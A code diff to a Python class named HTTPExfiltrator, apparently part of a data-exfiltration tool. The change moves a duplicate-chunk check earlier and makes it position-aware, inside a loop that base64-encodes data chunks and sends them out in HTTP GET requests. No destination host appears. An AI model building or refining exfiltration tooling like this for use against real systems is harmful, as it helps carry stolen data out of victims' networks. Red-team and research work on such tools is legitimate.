@@ -61,6 +61,11 @@ class HTTPExfiltrator:
             async with aiohttp.ClientSession() as session:
                 for idx, chunk in enumerate(chunks):
                     try:
+                        # Skip duplicates (position-aware: same content at same index)
+                        chunk_hash = hashlib.md5(f"{idx}:{chunk.hex()}".encode()).hexdigest()
+                        if chunk_hash in self.sent_chunks:
+                            continue
+
                         # Encode chunk as base64 for safe transmission
                         encoded = base64.b64encode(chunk).decode()
                         
@@ -72,11 +77,6 @@ class HTTPExfiltrator:
                             "data": encoded,
                             "hash": hashlib.md5(chunk).hexdigest()
                         }
-                        
-                        # Skip duplicates
-                        chunk_hash = hashlib.md5(chunk).hexdigest()
-                        if chunk_hash in self.sent_chunks:
-                            continue
                         
                         # Send via GET request
                         async with session.get(
